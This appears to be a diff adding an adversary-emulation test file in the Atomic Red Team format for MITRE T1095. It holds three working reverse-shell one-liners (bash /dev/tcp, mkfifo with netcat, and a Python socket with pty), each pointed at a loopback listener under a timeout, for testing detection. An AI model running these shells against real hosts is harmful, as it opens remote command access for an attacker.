@@ -1,0 +1,29 @@
+attack_technique: T1095
+display_name: Reverse shells over raw TCP (lab custom, loopback only)
+atomic_tests:
+- name: bash /dev/tcp reverse shell
+  description: Classic one-liner. The listener (started as a prerequisite) sends `id` and `exit`.
+  supported_platforms: [linux]
+  executor:
+    name: bash
+    command: |
+      timeout 10 bash -c 'bash -i >& /dev/tcp/127.0.0.1/9001 0>&1'
+      exit 0
+- name: mkfifo and netcat reverse shell
+  description: Named pipe wired between an interactive sh and netcat, for systems where nc has no -e.
+  supported_platforms: [linux]
+  executor:
+    name: sh
+    command: |
+      rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | timeout 10 /bin/sh -i 2>&1 | timeout 10 nc 127.0.0.1 9002 > /tmp/f
+      rm -f /tmp/f
+      exit 0
+    cleanup_command: rm -f /tmp/f
+- name: python socket reverse shell
+  description: Python connects out, duplicates the socket onto stdin/stdout/stderr and spawns a shell with pty.
+  supported_platforms: [linux]
+  executor:
+    name: sh
+    command: |
+      timeout 10 python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("127.0.0.1",9003));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn("/bin/sh")'
+      exit 0
